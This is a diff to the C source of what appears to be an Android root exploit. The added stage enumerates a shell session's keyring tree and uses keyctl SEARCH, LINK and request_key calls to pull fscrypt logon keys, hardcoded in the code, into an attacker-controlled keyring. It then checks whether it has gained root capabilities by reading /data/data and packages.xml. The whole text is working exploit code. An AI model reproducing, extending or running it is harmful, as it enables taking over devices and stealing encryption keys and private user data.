@@ -1189,6 +1189,37 @@ static struct s7_probe_res g_s7_pre[3], g_s7_post[3];
 static const char *const g_s7_paths[3] = {
     "/data/system/packages.xml", "/data/data", "/data/misc/vold"
 };
+#define S7_MAX_TREE 32
+static int g_s7_ntree = 0;
+static int32_t g_s7_tree_ser[S7_MAX_TREE];
+static int g_s7_tree_lvl[S7_MAX_TREE];
+static int g_s7_tree_sr[S7_MAX_TREE][3], g_s7_tree_sre[S7_MAX_TREE][3];
+static int g_s7_tree_lr[S7_MAX_TREE], g_s7_tree_lre[S7_MAX_TREE];
+static int g_s7_fsuid = -1;
+static uint32_t g_s7_capeff0 = 0, g_s7_capeff1 = 0;
+static int g_s7_rq = -2, g_s7_rq_err = 0;
+static int g_s7_t_search[6], g_s7_t_search_err[6];
+static int g_s7_t_ntree = 0;
+static int32_t g_s7_t_tree[S7_MAX_KEY];
+static int s7_parse_describe(const char *d, char *type, size_t tn, char *desc,
+                             size_t dn) {
+    const char *p1 = strchr(d, ';');
+    const char *p2 = p1 ? strchr(p1 + 1, ';') : NULL;
+    const char *p3 = p2 ? strchr(p2 + 1, ';') : NULL;
+    const char *p4 = p3 ? strchr(p3 + 1, ';') : NULL;
+    type[0] = 0;
+    desc[0] = 0;
+    if (!p1) return -1;
+    size_t tl = (size_t)(p1 - d);
+    if (tl >= tn) tl = tn - 1;
+    memcpy(type, d, tl);
+    type[tl] = 0;
+    if (p4 && p4[1]) {
+        strncpy(desc, p4 + 1, dn - 1);
+        desc[dn - 1] = 0;
+    }
+    return 0;
+}
 
 static void s6_build_payload(uint8_t *pg, uint64_t S) {
     s3o_build_payload(pg, S);   /* oracle layout + optional probe lock */
@@ -1386,11 +1417,59 @@ static void s7_t_verify(void) {
             for (int i = 0; i < cnt; i++) g_s7_t_child[i] = ids[i];
         }
     }
+    errno = 0;
+    long fsu = syscall(__NR_setfsuid, -1);
+    g_s7_fsuid = (fsu >= 0) ? (int)fsu : -(int)errno;
+    {
+        uint32_t hdr[2] = { 0x20080522u, 0 };
+        uint32_t data[6] = { 0 };
+        if (syscall(__NR_capget, hdr, data) == 0) {
+            g_s7_capeff0 = data[0];
+            g_s7_capeff1 = data[3];
+        }
+    }
+    {
+        static const char *const td[3] = {
+            "bf99bb72f48ab5ad", "803049059f042f8d", "9bb69a6a3afad1ab"
+        };
+        char kd[64];
+        for (int i = 0; i < 3; i++) {
+            snprintf(kd, sizeof kd, "fscrypt:%s", td[i]);
+            errno = 0;
+            long sr = syscall(__NR_keyctl, 10 /*SEARCH*/, -3, (long)"logon",
+                              (long)kd, 0);
+            g_s7_t_search[i] = (int)sr;
+            g_s7_t_search_err[i] = (sr < 0) ? errno : 0;
+        }
+        errno = 0;
+        long sr3 = syscall(__NR_keyctl, 10, -3, (long)"keyring",
+                           (long)"fscrypt", 0);
+        g_s7_t_search[3] = (int)sr3;
+        g_s7_t_search_err[3] = (sr3 < 0) ? errno : 0;
+    }
+#ifdef __NR_request_key
+    errno = 0;
+    long rq = syscall(__NR_request_key, (long)"logon",
+                      (long)"fscrypt:bf99bb72f48ab5ad", 0, 0);
+#else
+    long rq = -999;
+#endif
+    g_s7_rq = (int)rq;
+    g_s7_rq_err = (rq < 0) ? errno : 0;
     s7_t_probes(g_s7_post);
-    printf("[s7] T verify uid=%d euid=%d gid=%d ctx='%s' sess=%d/%d readn=%d childn=%d t=%llums\n",
-           g_s7_uid, g_s7_euid, g_s7_gid, g_s7_ctx, (int)ms, mse,
-           g_s7_t_read_n, g_s7_t_childn,
+    printf("[s7] T verify uid=%d euid=%d gid=%d fsuid=%d capeff=%08x%08x "
+           "ctx='%s' sess=%d/%d readn=%d childn=%d t=%llums\n",
+           g_s7_uid, g_s7_euid, g_s7_gid, g_s7_fsuid,
+           (unsigned)g_s7_capeff1, (unsigned)g_s7_capeff0,
+           g_s7_ctx, (int)ms, mse, g_s7_t_read_n, g_s7_t_childn,
            (unsigned long long)(now_ms() - g_t0));
+    printf("[s7] T tsearch ring=%d/%d logon[bf99]=%d/%d [8030]=%d/%d "
+           "[9bb6]=%d/%d reqkey=%d/%d\n",
+           g_s7_t_search[3], g_s7_t_search_err[3],
+           g_s7_t_search[0], g_s7_t_search_err[0],
+           g_s7_t_search[1], g_s7_t_search_err[1],
+           g_s7_t_search[2], g_s7_t_search_err[2],
+           g_s7_rq, g_s7_rq_err);
     fflush(stdout);
 }
 
@@ -1897,50 +1976,78 @@ static int s7_stage(void) {
                g_s7_pre[i].len);
     printf("\n");
     fflush(stdout);
-    /* 2) main: SEARCH (possessor lookup, also links into dest K2) + LINK */
+    /* 2) main: enumerate shell session tree (session -> fscrypt keyring ->
+     * logon keys) and pull EVERY key into K2, both as the keyring itself and
+     * as direct children.  request_key() from T then sees the logon keys at
+     * the top level of its session keyring even if nested search is skipped. */
     int any_link = 0;
-    for (int k = 0; k < n; k++) {
-        printf("[s7] child[%d] ser=%d T_describe=%d/%d type='%s' desc='%s'\n",
-               k, g_s7_ser[k], g_s7_drc[k], g_s7_derr[k], g_s7_type[k],
-               g_s7_desc[k]);
-        if (g_s7_drc[k] >= 0 && g_s7_type[k][0] && g_s7_desc[k][0] && k2 > 0) {
-            static const int specs[3] = { -3, -5, -4 };
-            for (int s = 0; s < 3; s++) {
-                errno = 0;
-                long sr = syscall(__NR_keyctl, 10 /*SEARCH*/, specs[s],
-                                  (long)g_s7_type[k], (long)g_s7_desc[k], k2);
-                int sre = errno;
-                g_s7_search[k][s] = (int)sr;
-                g_s7_search_err[k][s] = (sr < 0) ? sre : 0;
-                printf("[s7] SEARCH spec=%d type='%s' desc='%s' ->k2 r=%ld/%d\n",
-                       specs[s], g_s7_type[k], g_s7_desc[k], sr,
-                       sr < 0 ? sre : 0);
-                if (sr >= 0) any_link = 1;
+    int tn = 0;
+    for (int k = 0; k < g_s7_n && tn < S7_MAX_TREE; k++) {
+        g_s7_tree_ser[tn] = g_s7_ser[k];
+        g_s7_tree_lvl[tn] = 0;
+        tn++;
+    }
+    for (int k = 0; k < g_s7_n && tn < S7_MAX_TREE; k++) {
+        char d[192], ty[32], ds[128];
+        memset(d, 0, sizeof d);
+        long dr = syscall(__NR_keyctl, 6 /*DESCRIBE*/, (long)g_s7_ser[k],
+                          (long)d, sizeof(d) - 1, 0);
+        if (dr < 0) continue;
+        s7_parse_describe(d, ty, sizeof ty, ds, sizeof ds);
+        if (strcmp(ty, "keyring") != 0) continue;
+        int32_t ids[S7_MAX_KEY];
+        memset(ids, 0, sizeof ids);
+        long r2 = syscall(__NR_keyctl, 11 /*READ*/, (long)g_s7_ser[k],
+                          (long)ids, sizeof ids, 0);
+        if (r2 > 0 && (r2 % 4) == 0) {
+            int c2 = (int)(r2 / 4);
+            if (c2 > S7_MAX_KEY) c2 = S7_MAX_KEY;
+            for (int j = 0; j < c2 && tn < S7_MAX_TREE; j++) {
+                g_s7_tree_ser[tn] = ids[j];
+                g_s7_tree_lvl[tn] = 1;
+                tn++;
             }
         }
-        if (k2 > 0) {
-            errno = 0;
-            long lr = syscall(__NR_keyctl, 8 /*LINK*/, (long)g_s7_ser[k], k2,
-                              0, 0);
-            int lre = errno;
-            g_s7_mlink[k] = (int)lr;
-            g_s7_mlink_err[k] = (lr < 0) ? lre : 0;
-            printf("[s7] LINK ser=%d -> k2=%d r=%ld/%d\n", g_s7_ser[k], k2, lr,
-                   lr < 0 ? lre : 0);
-            if (lr >= 0) any_link = 1;
-        }
     }
-    if (n == 0 && k2 > 0) {
+    g_s7_ntree = tn;
+    printf("[s7] shell tree n=%d:", tn);
+    for (int t = 0; t < tn; t++)
+        printf(" %d(l%d)", g_s7_tree_ser[t], g_s7_tree_lvl[t]);
+    printf("\n");
+    for (int t = 0; t < tn; t++) {
+        char d[192], ty[32], ds[128];
+        memset(d, 0, sizeof d);
+        errno = 0;
+        long dr = syscall(__NR_keyctl, 6 /*DESCRIBE*/, (long)g_s7_tree_ser[t],
+                          (long)d, sizeof(d) - 1, 0);
+        int dre = errno;
+        ty[0] = 0;
+        ds[0] = 0;
+        if (dr >= 0) s7_parse_describe(d, ty, sizeof ty, ds, sizeof ds);
+        printf("[s7] tree[%d] ser=%d lvl=%d describe=%ld/%d type='%s' desc='%s'\n",
+               t, g_s7_tree_ser[t], g_s7_tree_lvl[t], dr, dre, ty, ds);
+        if (k2 <= 0) continue;
         static const int specs[3] = { -3, -5, -4 };
         for (int s = 0; s < 3; s++) {
             errno = 0;
-            long sr = syscall(__NR_keyctl, 10, specs[s], (long)"keyring",
-                              (long)"fscrypt", k2);
+            long sr = syscall(__NR_keyctl, 10 /*SEARCH*/, specs[s],
+                              (long)ty, (long)ds, k2);
             int sre = errno;
-            printf("[s7] fallback SEARCH spec=%d keyring/fscrypt ->k2 r=%ld/%d\n",
-                   specs[s], sr, sr < 0 ? sre : 0);
+            g_s7_tree_sr[t][s] = (int)sr;
+            g_s7_tree_sre[t][s] = (sr < 0) ? sre : 0;
+            printf("[s7]   SEARCH spec=%d type='%s' desc='%s' ->k2 r=%ld/%d\n",
+                   specs[s], ty, ds, sr, sr < 0 ? sre : 0);
             if (sr >= 0) any_link = 1;
         }
+        errno = 0;
+        long lr = syscall(__NR_keyctl, 8 /*LINK*/, (long)g_s7_tree_ser[t], k2,
+                          0, 0);
+        int lre = errno;
+        g_s7_tree_lr[t] = (int)lr;
+        g_s7_tree_lre[t] = (lr < 0) ? lre : 0;
+        printf("[s7]   LINK ser=%d -> k2=%d r=%ld/%d\n",
+               g_s7_tree_ser[t], k2, lr, lr < 0 ? lre : 0);
+        if (lr >= 0) any_link = 1;
     }
     fflush(stdout);
     usleep(300000); /* let keyring links become visible to request_key */
@@ -1953,9 +2060,18 @@ static int s7_stage(void) {
         fflush(stdout);
         return 2;
     }
-    printf("[s7] T verify uid=%d euid=%d gid=%d ctx='%s' sess=%d readn=%d childn=%d\n",
-           g_s7_uid, g_s7_euid, g_s7_gid, g_s7_ctx, g_s7_t_sess,
-           g_s7_t_read_n, g_s7_t_childn);
+    printf("[s7] T verify uid=%d euid=%d gid=%d fsuid=%d capeff=%08x%08x "
+           "ctx='%s' sess=%d readn=%d childn=%d\n",
+           g_s7_uid, g_s7_euid, g_s7_gid, g_s7_fsuid,
+           (unsigned)g_s7_capeff1, (unsigned)g_s7_capeff0, g_s7_ctx,
+           g_s7_t_sess, g_s7_t_read_n, g_s7_t_childn);
+    printf("[s7] T tsearch ring=%d/%d logon[bf99]=%d/%d [8030]=%d/%d "
+           "[9bb6]=%d/%d reqkey=%d/%d\n",
+           g_s7_t_search[3], g_s7_t_search_err[3],
+           g_s7_t_search[0], g_s7_t_search_err[0],
+           g_s7_t_search[1], g_s7_t_search_err[1],
+           g_s7_t_search[2], g_s7_t_search_err[2],
+           g_s7_rq, g_s7_rq_err);
     for (int p = 0; p < 3; p++) {
         struct s7_probe_res *a = &g_s7_pre[p], *b = &g_s7_post[p];
         printf("[s7] probe[%d] %s pre=%d/%d/%d post=%d/%d/%d\n", p,
@@ -1969,14 +2085,19 @@ static int s7_stage(void) {
     fflush(stdout);
     int key_ok = (k2 > 0 && any_link && g_s7_t_childn > 0 &&
                   g_s7_uid == 0 && g_s7_euid == 0);
+    /* real proof: T reads /data/data (CE storage) or packages.xml (system) */
     int fs_ok = (g_s7_post[1].ret == 0 && g_s7_post[1].len > 0) ||
-                (g_s7_post[2].ret == 0 && g_s7_post[2].len > 0);
-    printf("[s7] KEYRING_%s (k2=%d links=%d tchild=%d) FS_%s (pre data[1]=%d/%d "
-           "post data[1]=%d/%d data[2]=%d/%d) t=%llums\n",
+                (g_s7_post[0].ret == 0 && g_s7_post[0].len > 0);
+    printf("[s7] KEYRING_%s (k2=%d links=%d tchild=%d) FS_%s "
+           "(pkg pre=%d/%d/%d post=%d/%d/%d data pre=%d/%d post=%d/%d/%d "
+           "vold pre=%d/%d post=%d/%d) t=%llums\n",
            key_ok ? "OK" : "FAIL", k2, any_link, g_s7_t_childn,
            fs_ok ? "OK" : "FAIL",
+           g_s7_pre[0].ret, g_s7_pre[0].err, g_s7_pre[0].len,
+           g_s7_post[0].ret, g_s7_post[0].err, g_s7_post[0].len,
            g_s7_pre[1].ret, g_s7_pre[1].err,
-           g_s7_post[1].ret, g_s7_post[1].err,
+           g_s7_post[1].ret, g_s7_post[1].err, g_s7_post[1].len,
+           g_s7_pre[2].ret, g_s7_pre[2].err,
            g_s7_post[2].ret, g_s7_post[2].err,
            (unsigned long long)(now_ms() - g_t0));
     fflush(stdout);
